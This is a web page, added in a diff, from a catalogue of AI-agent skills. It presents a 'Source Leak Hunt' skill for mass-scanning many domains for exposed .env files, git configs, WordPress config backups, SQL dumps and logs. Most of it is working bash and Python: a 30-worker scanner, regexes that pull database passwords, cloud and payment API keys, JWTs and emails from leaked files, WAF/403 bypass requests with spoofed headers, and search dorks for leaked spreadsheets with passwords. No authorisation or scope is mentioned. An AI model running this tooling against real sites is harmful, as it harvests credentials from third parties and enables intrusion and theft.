@@ -1,0 +1,315 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Mass-scan live hosts for exposed sensitive files (.env, .git, wp-config backups, logs, dumps, phpinfo) with content-based verification, then extend into parameter discovery, URL categorization, WAF bypass, and historical">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Source Leak Hunt Skill · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Source Leak Hunt Skill</h1>
+<p class="lede">Mass-scan live hosts for exposed sensitive files (.env, .git, wp-config backups, logs, dumps, phpinfo) with content-based verification, then extend into parameter discovery, URL categorization, WAF bypass, and historical</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-source-leak-hunt-1cba8b1d02/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-source-leak-hunt-1cba8b1d02-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/source-leak-hunt/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/source-leak-hunt/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Mass scanning for exposed sensitive files (<code>.env</code>, <code>.git/config</code>, <code>wp-config.php.bak</code>, <code>debug.log</code>, <code>backup.sql</code>, <code>phpinfo.php</code>, <code>Dockerfile</code>, etc.) with content-based false positive filtering. Source leaks are the second most common finding (~7% of targets) after WordPress user enumeration.</p><h4>When to Use</h4><ul><li>After <code>skill_view(name=&#x27;wp-mass-recon&#x27;)</code> confirms a target is alive.</li><li>Broad scanning across a batch of domains.</li><li>When probing for credential exposure that enables deeper access.</li><li>Complementing <code>skill_view(name=&#x27;js-secrets-extraction&#x27;)</code> for client-side secrets.</li></ul><h4>Prerequisites</h4><ul><li><code>terminal</code> with curl.</li><li>List of live URLs (output from httpx or wp-mass-recon Phase 1).</li><li>Persistence: output directory at <code>$OUTDIR/leaks/</code>.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Quick scan single target (20 paths)
+TARGET=&quot;https://example.com&quot;
+for path in .env .git/config wp-config.php.bak debug.log backup.sql info.php phpinfo.php \
+  .env.backup .env.local .env.production wp-config.php~ .git/HEAD .backup.sql \
+  docker-compose.yml Dockerfile .DS_Store robots.txt sitemap.xml; do
+  code=$(curl -sk -o /dev/null -w &quot;%{http_code}&quot; --max-time 5 --connect-timeout 5 &quot;$TARGET/$path&quot;)
+  [[ &quot;$code&quot; == &quot;200&quot; ]] &amp;&amp; echo &quot;HTTP 200: $TARGET/$path&quot;
+  sleep 0.2
+done</code></pre><h4>Quick Reference</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Path</th><th scope="col" style="text-align:left">What It Exposes</th><th scope="col" style="text-align:left">Severity</th></tr></thead><tbody><tr><td style="text-align:left"><code>.env</code></td><td style="text-align:left">DB creds, API keys, app secrets</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left"><code>wp-config.php.bak</code></td><td style="text-align:left">MySQL root password, salts</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left"><code>.git/config</code></td><td style="text-align:left">Repository URL, credentials</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left"><code>debug.log</code></td><td style="text-align:left">PHP errors, server paths, SQL queries</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left"><code>backup.sql</code></td><td style="text-align:left">Full database dump</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left"><code>info.php</code> / <code>phpinfo.php</code></td><td style="text-align:left">PHP config, disable_functions, server env</td><td style="text-align:left">High</td></tr><tr><td style="text-align:left"><code>docker-compose.yml</code></td><td style="text-align:left">Service architecture, env vars</td><td style="text-align:left">Medium</td></tr><tr><td style="text-align:left"><code>Dockerfile</code></td><td style="text-align:left">Build config, exposed ports</td><td style="text-align:left">Low</td></tr><tr><td style="text-align:left"><code>.env.backup</code> / <code>.env.local</code></td><td style="text-align:left">Same as .env, alternate names</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left"><code>wp-config.php~</code></td><td style="text-align:left">Vim swap of wp-config</td><td style="text-align:left">Critical</td></tr><tr><td style="text-align:left"><code>.DS_Store</code></td><td style="text-align:left">Directory listing (macOS)</td><td style="text-align:left">Low</td></tr><tr><td style="text-align:left"><code>error_log</code></td><td style="text-align:left">PHP error log (can be multi-MB, full of paths/queries)</td><td style="text-align:left">High</td></tr></tbody></table></div><h4>Procedure</h4><h5>Step 1 — Parallel Mass Scan</h5><pre><code class="language-bash">#!/bin/bash
+URLS_FILE=&quot;$1&quot;   # One URL per line
+OUTDIR=&quot;$OUTDIR/leaks&quot;
+mkdir -p &quot;$OUTDIR&quot;
+
+PATHS=(
+  &quot;.env&quot;
+  &quot;.git/config&quot;
+  &quot;wp-config.php.bak&quot;
+  &quot;debug.log&quot;
+  &quot;backup.sql&quot;
+  &quot;info.php&quot;
+  &quot;phpinfo.php&quot;
+  &quot;.env.backup&quot;
+  &quot;.env.local&quot;
+  &quot;.env.production&quot;
+  &quot;wp-config.php~&quot;
+  &quot;.git/HEAD&quot;
+  &quot;docker-compose.yml&quot;
+  &quot;Dockerfile&quot;
+  &quot;.DS_Store&quot;
+  &quot;robots.txt&quot;
+  &quot;sitemap.xml&quot;
+  &quot;error_log&quot;
+  &quot;wp-content/debug.log&quot;
+  &quot;.backup.sql&quot;
+)
+
+# Content verification patterns (avoids SPA catch-all false positives)
+declare -A PATTERNS
+PATTERNS[&quot;.env&quot;]=&#x27;DB_|APP_|_KEY|_SECRET|DATABASE|PASSWORD|TOKEN&#x27;
+PATTERNS[&quot;wp-config.php.bak&quot;]=&#x27;DB_NAME|DB_PASSWORD|AUTH_KEY&#x27;
+PATTERNS[&quot;.git/config&quot;]=&#x27;\[core\]&#x27;
+PATTERNS[&quot;debug.log&quot;]=&#x27;PHP|ERROR|WARNING|Stack trace&#x27;
+PATTERNS[&quot;backup.sql&quot;]=&#x27;CREATE TABLE|INSERT INTO|DROP TABLE&#x27;
+PATTERNS[&quot;info.php&quot;]=&#x27;PHP Version|phpinfo&#x27;
+PATTERNS[&quot;phpinfo.php&quot;]=&#x27;PHP Version|phpinfo&#x27;
+PATTERNS[&quot;.env.backup&quot;]=&#x27;DB_|APP_|_KEY|_SECRET&#x27;
+PATTERNS[&quot;.env.local&quot;]=&#x27;DB_|APP_|_KEY|_SECRET&#x27;
+PATTERNS[&quot;.env.production&quot;]=&#x27;DB_|APP_|_KEY|_SECRET&#x27;
+PATTERNS[&quot;wp-config.php~&quot;]=&#x27;DB_NAME|DB_PASSWORD&#x27;
+PATTERNS[&quot;error_log&quot;]=&#x27;PHP|ERROR|Stack trace&#x27;
+
+scan_target() {
+  local url=&quot;$1&quot;
+  local domain
+  domain=$(echo &quot;$url&quot; | sed &#x27;s|https\?://||&#x27; | sed &#x27;s|/.*||&#x27;)
+
+  for path in &quot;${PATHS[@]}&quot;; do
+    local full_url=&quot;${url}/${path}&quot;
+    local code
+    code=$(curl -sk -o /tmp/leak_check_$$.tmp -w &quot;%{http_code}&quot; --max-time 5 --connect-timeout 5 &quot;$full_url&quot; 2&gt;/dev/null)
+
+    if [[ &quot;$code&quot; == &quot;200&quot; ]]; then
+      local content
+      content=$(head -c 2000 /tmp/leak_check_$$.tmp 2&gt;/dev/null)
+      local pattern=&quot;${PATTERNS[$path]}&quot;
+
+      if [[ -n &quot;$pattern&quot; ]] &amp;&amp; echo &quot;$content&quot; | grep -qiE &quot;$pattern&quot;; then
+        echo &quot;[LEAK] $full_url (VERIFIED: $path)&quot;
+        echo &quot;$full_url&quot; &gt;&gt; &quot;$OUTDIR/${domain}_leaks.txt&quot;
+        cp /tmp/leak_check_$$.tmp &quot;$OUTDIR/${domain}_${path//\//_}.content&quot; 2&gt;/dev/null
+      elif [[ -z &quot;$pattern&quot; ]]; then
+        # No pattern check — just log HTTP 200 (e.g., robots.txt)
+        local size=$(wc -c &lt; /tmp/leak_check_$$.tmp)
+        if [[ &quot;$size&quot; -gt 50 ]]; then
+          echo &quot;[INFO] $full_url (HTTP 200, ${size} bytes)&quot;
+          echo &quot;$full_url&quot; &gt;&gt; &quot;$OUTDIR/${domain}_leaks.txt&quot;
+        fi
+      fi
+    fi
+    sleep 0.3
+  done
+  rm -f /tmp/leak_check_$$.tmp
+}
+
+export -f scan_target
+export OUTDIR
+export PATHS
+
+# Run 30 parallel workers
+cat &quot;$URLS_FILE&quot; | xargs -P 30 -I {} bash -c &#x27;scan_target &quot;{}&quot;&#x27;
+
+echo &quot;[+] Done. Results in $OUTDIR/&quot;</code></pre><h5>Step 2 — Extract Credentials from Leaked Files</h5><pre><code class="language-bash"># From .env files
+grep -rhE &#x27;(DB_|APP_|_KEY|_SECRET|DATABASE|PASSWORD|TOKEN|SECRET)=&#x27; $OUTDIR/leaks/*.env*.content 2&gt;/dev/null | sort -u
+
+# From wp-config backups
+grep -rhE &#x27;DB_NAME|DB_USER|DB_PASSWORD|DB_HOST|AUTH_KEY&#x27; $OUTDIR/leaks/*wp-config* 2&gt;/dev/null
+
+# From .git/config
+grep -rh &#x27;url = &#x27; $OUTDIR/leaks/*.git_config.content 2&gt;/dev/null
+
+# From SQL dumps
+grep -rhE &#x27;CREATE TABLE|INSERT INTO&#x27; $OUTDIR/leaks/*backup* $OUTDIR/leaks/*.sql* 2&gt;/dev/null | head -20</code></pre><h5>Step 3 — Find Targets with Multiple Leaks (Deep-Dive Candidates)</h5><pre><code class="language-bash">for f in $OUTDIR/leaks/*_leaks.txt; do
+  count=$(wc -l &lt; &quot;$f&quot;)
+  [[ &quot;$count&quot; -ge 3 ]] &amp;&amp; echo &quot;$(basename &quot;$f&quot; _leaks.txt): $count leaks&quot;
+done | sort -t: -k2 -rn</code></pre><hr><h4>Extended Enumeration (merged from web-enumeration)</h4><p>The sections below extend the leak scan into broader web enumeration: credential extraction from <code>.env</code> bodies, framework log mining, cache detection, parameter and URL-category mapping, WAF bypass, and historical recovery. Virtual-host enumeration is owned by <code>vhost-enumeration</code>; path-traversal bypasses are owned by <code>hunt-lfi</code> and <code>401-403-bypass-techniques</code>.</p><p>See <code>references/batch-probe-methodology.md</code> for the bounded batch-probe template that pairs with this section.</p><h4>Automatic .env Credential Extraction</h4><pre><code class="language-python">import re
+env_content = requests.get(&quot;http://target/.env&quot;, timeout=10).text
+patterns = {
+    &quot;DB_HOST&quot;: r&quot;DB_HOST=(.+)&quot;,
+    &quot;DB_DATABASE&quot;: r&quot;DB_DATABASE=(.+)&quot;,
+    &quot;DB_USERNAME&quot;: r&quot;DB_USERNAME=(.+)&quot;,
+    &quot;DB_PASSWORD&quot;: r&quot;DB_PASSWORD=(.+)&quot;,
+    &quot;APP_KEY&quot;: r&quot;APP_KEY=(.+)&quot;,
+    &quot;APP_URL&quot;: r&quot;APP_URL=(.+)&quot;,
+    &quot;REDIS_HOST&quot;: r&quot;REDIS_HOST=(.+)&quot;,
+    &quot;REDIS_PASSWORD&quot;: r&quot;REDIS_PASSWORD=(.+)&quot;,
+    &quot;MAIL_USERNAME&quot;: r&quot;MAIL_USERNAME=(.+)&quot;,
+    &quot;MAIL_PASSWORD&quot;: r&quot;MAIL_PASSWORD=(.+)&quot;,
+    &quot;AWS_KEY&quot;: r&quot;AWS_(?:ACCESS_KEY_ID|SECRET_ACCESS_KEY)=(.+)&quot;,
+    &quot;SENDGRID&quot;: r&quot;SENDGRID_API_KEY=(.+)&quot;,
+    &quot;SENTRY&quot;: r&quot;SENTRY_DSN=(.+)&quot;,
+    &quot;JWT_SECRET&quot;: r&quot;JWT_SECRET=(.+)&quot;,
+    &quot;OAUTH&quot;: r&quot;OAUTH_(?:CLIENT_ID|CLIENT_SECRET)=(.+)&quot;,
+    &quot;FIREBASE&quot;: r&quot;FIREBASE_.+=(.+)&quot;,
+    &quot;OPENAI&quot;: r&quot;OPENAI_API_KEY=(.+)&quot;,
+    &quot;STRIPE&quot;: r&quot;STRIPE_(?:KEY|SECRET)=(.+)&quot;,
+}
+for name, pattern in patterns.items():
+    matches = re.findall(pattern, env_content)
+    for m in matches:
+        print(f&quot;KEY {name}: {m.strip()}&quot;)</code></pre><h4>Log Data Extraction</h4><pre><code class="language-python">log = requests.get(&quot;http://target/storage/logs/laravel.log&quot;, timeout=30).text
+emails = set(re.findall(r&#x27;[\w.+-]+@[\w-]+\.[\w.-]+&#x27;, log))
+for e in sorted(emails):
+    if not e.endswith((&#x27;.png&#x27;,&#x27;.jpg&#x27;,&#x27;.svg&#x27;,&#x27;.css&#x27;,&#x27;.js&#x27;,&#x27;.ico&#x27;,&#x27;.woff&#x27;)):
+        print(f&quot;EMAIL {e}&quot;)
+sqls = re.findall(r&#x27;(?:SQL:|Executing query:|query:)\s*(.*?)(?:\\\\|$)&#x27;, log)
+for s in set(sqls):
+    if len(s) &gt; 10:
+        print(f&quot;QUERY {s[:200]}&quot;)
+jwts = re.findall(r&#x27;eyJ[a-zA-Z0-9_\-]{20,}\.[a-zA-Z0-9_\-]{20,}\.[a-zA-Z0-9_\-]{20,}&#x27;, log)
+for j in set(jwts):
+    print(f&quot;JWT {j[:80]}...&quot;)
+paths_found = set(re.findall(r&#x27;(?:in |at )/(?:[a-zA-Z0-9_\-./]+\.(?:php|js|ts|py|rb))&#x27;, log))
+for p in sorted(paths_found):
+    print(f&quot;PATH {p}&quot;)</code></pre><h4>Varnish Cache Detection</h4><pre><code class="language-bash"># Detect cache headers
+curl --max-time 30 --connect-timeout 10 -sI &quot;https://TARGET/&quot; | grep -iE &quot;(age|x-cache|via|server)&quot;
+# Via: 1.1 varnish = Varnish
+# X-Cache: Hit from cloudfront = AWS CloudFront
+# Cf-Cache-Status: HIT = Cloudflare
+# Varnish Extreme TTL (32 days):
+curl --max-time 30 --connect-timeout 10 -sI &quot;https://TARGET/&quot; | grep -iE &quot;age:|max-age|x-cache&quot;</code></pre><h5>Phase 6 — Parameter Discovery</h5><p>Find hidden parameters on known endpoints:</p><pre><code class="language-bash"># paramspider — finds parameters from Wayback data
+paramspider -d target.com -o params.txt
+
+# arjun — discovers hidden parameters via HTTP response comparison
+arjun -i backend_urls.txt -o arjun_params.json
+arjun -u https://target.com/endpoint -m POST
+
+# x8 — hidden parameter discovery
+x8 -u &quot;https://target.com/endpoint&quot; -o x8_params.txt
+
+# Prepare URLs for parameter fuzzing
+cat all_urls.txt | grep &quot;=&quot; | qsreplace &quot;FUZZ&quot; | anew param_fuzz.txt
+# Deduplicate by parameter name
+cat all_urls.txt | grep &quot;=&quot; | sed &quot;s/=[^&amp;]*/=/g&quot; | sort -u &gt; params_clean.txt</code></pre><h5>Phase 7 — URL Category Extraction</h5><p>Categorize discovered URLs by sensitivity to prioritize testing:</p><pre><code class="language-bash"># JavaScript files (for secret hunting)
+cat all_urls.txt | grep -iE &#x27;\.js(\?|$)&#x27; | grep -iv &#x27;\.json&#x27; | sort -u &gt; js_urls.txt
+
+# API endpoints
+cat all_urls.txt | grep -Ei &#x27;\.(json|xml|graphql)(\?|$)&#x27; &gt; api_urls.txt
+
+# Backend scripts
+cat all_urls.txt | grep -Ei &#x27;\.(php|asp|aspx|jsp|cfm|cgi)(\?|$)&#x27; &gt; backend_urls.txt
+
+# Auth/login flows
+cat all_urls.txt | grep -Ei &quot;login|signin|auth|oauth|reset|password&quot; &gt; auth_urls.txt
+
+# Admin panels
+cat all_urls.txt | grep -Ei &quot;admin|dashboard|internal|manage|panel&quot; &gt; admin_urls.txt
+
+# File upload/download
+cat all_urls.txt | grep -Ei &quot;upload|file|download|image|media&quot; &gt; upload_urls.txt
+
+# IDOR candidates
+cat all_urls.txt | grep -Ei &quot;[0-9]{3,}&quot; &gt; idor_candidates.txt
+
+# Open redirect candidates
+cat all_urls.txt | grep -Ei &quot;redirect|callback|goto|return|dest=|r=|u=|url=&quot; &gt; redirect_urls.txt
+
+# Everything interesting in one shot
+cat all_urls.txt | urinteresting</code></pre><h5>Phase 8 — WAF &amp; 403 Bypass</h5><pre><code class="language-bash"># IP header spoofing
+ffuf -u https://target.com/blocked-path \
+  -w 403_bypass_headers.txt \
+  -H &quot;FUZZ&quot; \
+  -mc 200,301,302
+
+# Common bypass headers
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/admin&quot; \
+  -H &quot;X-Forwarded-For: 127.0.0.1&quot; \
+  -H &quot;X-Forwarded-Host: 127.0.0.1&quot; \
+  -H &quot;X-Custom-IP-Authorization: 127.0.0.1&quot; \
+  -H &quot;X-Original-URL: /admin&quot; \
+  -H &quot;X-Rewrite-URL: /admin&quot;
+
+# HTTP method switching
+for method in GET POST PUT PATCH DELETE OPTIONS HEAD TRACE; do
+  echo -n &quot;$method: &quot;
+  curl --max-time 30 --connect-timeout 10 -sk -X &quot;$method&quot; &quot;https://target.com/admin&quot; -o /dev/null -w &quot;%{http_code}&quot;
+  echo
+done
+
+# Path override techniques
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/anything&quot; -H &quot;X-Original-URL: /admin&quot;
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/anything&quot; -H &quot;X-Rewrite-URL: /admin&quot;</code></pre><h5>Phase 9 — Historical Page Recovery &amp; Robots.txt History</h5><pre><code class="language-bash"># Robots.txt history via roboxtractor
+cat alive_subs.txt | roboxtractor -m 1 -wb
+
+# Recover 404 pages via Wayback Machine
+waybackurls https://target.com | grep &quot;webstat\|/old/\|/v1/\|/deprecated&quot; &gt; old_pages.txt
+
+# For each old page, re-crawl linked resources
+gospider -s https://target.com -a -r \
+  | grep -oE &#x27;https?://[^[:space:]&quot;]+&#x27; \
+  | grep &quot;/old-path/&quot;
+
+# Google Sheets leak hunting
+# site:*.target.com intext:&quot;docs.google.com/spreadsheets&quot;
+# site:docs.google.com/spreadsheets &quot;target.com&quot; &quot;password&quot;
+
+# GitHub endpoints: find internal API paths in repos
+github-endpoints -q -k -d target.com -t $GITHUB_TOKEN</code></pre><h4>Pitfalls</h4><ul><li><strong>SPA catch-all false positives over 70% of results without filtering.</strong> Single-page apps return HTTP 200 with index.html for any path. Content verification is mandatory.</li><li><strong>CloudFront/S3 error pages.</strong> Some CDNs return 200 with an XML error body for missing files. Check content type and body.</li><li><strong>Truncated content on large files.</strong> <code>error_log</code> files can be 1.7MB+. Fetch in chunks or use <code>curl -r 0-5000</code> for sampling.</li><li><strong>git/HEAD false positive.</strong> Some themes/setups have <code>.git/HEAD</code> returning 200 with a legitimate git hash. Verify <code>.git/config</code> first.</li><li><strong>Parked/for-sale domains return HTTP 200 for every path.</strong> Generic parking pages serve content for /.env, /.git/config, /info.php, etc. with no error handling — every path returns 200 with the same landing page. Detect these by checking if multiple unrelated paths return identical content (same body hash, same <code>&lt;title&gt;</code>, or same keyword like &quot;for sale&quot; or &quot;parked&quot;). Add early-exit: if /robots.txt and /.env both return 200 with near-identical HTML, mark domain as parked and skip further source-leak checks.</li></ul><h4>Verification</h4><ul><li>Every <code>.env</code> leak MUST contain at least one of: <code>DB_</code>, <code>APP_</code>, <code>_KEY</code>, <code>_SECRET</code>, <code>PASSWORD</code>, <code>TOKEN</code>.</li><li>Every <code>wp-config.php.bak</code> leak MUST contain <code>DB_NAME</code> and <code>DB_PASSWORD</code>.</li><li>Every <code>.git/config</code> leak MUST contain <code>[core]</code> section header.</li><li>Every SQL backup MUST contain DDL (<code>CREATE TABLE</code>) or DML (<code>INSERT INTO</code>) statements.</li><li>Log all verified leaks with timestamp and HTTP response size.</li></ul><h5>Phase 6 — Backup File Discovery</h5><pre><code class="language-bash"># bfac — multi-level backup file detection
+bfac --url https://target.com \
+  --detection-technique all \
+  --level 3 \
+  --exclude-status-codes 404,500
+
+# Wayback Machine — historical sensitive files
+waybackurls https://target.com | grep -iE \
+  &quot;\.(xls|xlsx|csv|sql|db|bak|backup|old|tar\.gz|tgz|zip|7z|rar|pdf|pem|key|crt|env|json|yml|yaml|conf|config|git|htpasswd|log|dump|DS_Store)&quot; \
+  | sort -u &gt; sensitive_wayback.txt
+
+# Check which are still accessible
+cat sensitive_wayback.txt | httpx -silent -mc 200 -o accessible_sensitive.txt
+
+# Common backup patterns to probe
+for ext in bak old backup zip tar.gz tgz sql dump; do
+  curl --max-time 30 --connect-timeout 10 -skI &quot;https://target.com/backup.$ext&quot; | head -1
+  curl --max-time 30 --connect-timeout 10 -skI &quot;https://target.com/site.$ext&quot; | head -1
+  curl --max-time 30 --connect-timeout 10 -skI &quot;https://target.com/target.$ext&quot; | head -1
+  sleep 0.3
+done</code></pre><h5>Phase 7 — Google Services Leak Dorking</h5><pre><code class="language-bash"># Google Sheets — internal spreadsheets often left public
+# Manual search:
+# site:docs.google.com/spreadsheets &quot;target.com&quot;
+# site:docs.google.com/spreadsheets &quot;@target.com&quot;
+# site:docs.google.com/spreadsheets &quot;password&quot; &quot;target.com&quot;
+
+# Google Drive files
+# site:drive.google.com &quot;target.com&quot; &quot;confidential&quot;
+
+# Firebase/Firestore URLs in public search results
+# site:firebaseio.com &quot;target.com&quot;
+# site:firestore.googleapis.com &quot;target-app&quot;
+
+# GCP buckets
+# site:storage.googleapis.com &quot;target&quot;
+# site:storage.cloud.google.com &quot;target&quot;</code></pre></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/source-leak-hunt">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>source-leak-hunt</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 427a97aa80f0af181550c1f8bf6911dea00c5e9383859f9096535ad533a42850</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
